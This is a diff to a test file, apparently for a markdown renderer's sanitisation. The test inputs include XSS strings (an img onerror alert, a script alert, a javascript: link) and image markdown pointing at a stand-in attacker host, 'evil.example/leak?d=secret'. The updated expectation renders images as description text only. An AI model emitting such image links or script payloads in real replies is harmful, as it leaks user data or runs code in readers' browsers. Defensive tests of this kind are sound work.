@@ -216,10 +216,12 @@ MARKDOWN = [
      '<p>&lt;img src=x onerror=alert(1)&gt;&lt;script&gt;alert(2)&lt;/script&gt;</p>'),
     ('[run](javascript:alert(1)) [rel](src/main.rs)',
      '<p>run<span class="target"> (javascript:alert(1))</span> rel<span class="target"> (src/main.rs)</span></p>'),
-    ('![chart](https://evil.example/leak?d=secret)',
-     '<p><a href="https://evil.example/leak?d=secret" rel="noopener noreferrer nofollow" target="_blank" '
-     'title="https://evil.example/leak?d=secret">image: chart</a><span class="target"> '
-     '(https://evil.example/leak?d=secret)</span></p>'),
+    # As the full screen's: an image's description alone, never loaded nor linked.
+    ('![chart **now**](https://evil.example/leak?d=secret) and ![](https://evil.example/x)',
+     '<p>chart <strong>now</strong> and </p>'),
+    # A backslash breaks a line only before one its paragraph goes on in; shown otherwise.
+    ('one\\\ntwo\\\n- a\\\n  b\\\n\n# H\\\nx\\\\\ny\\',
+     '<p>one\ntwo\\</p><ul class="joined"><li><p>a\nb\\</p></li></ul><h1>H\\</h1><p>x\\\ny\\</p>'),
 ]
 
 # A reply's markdown, the text selected of what it shows (its first occurrence), and what that
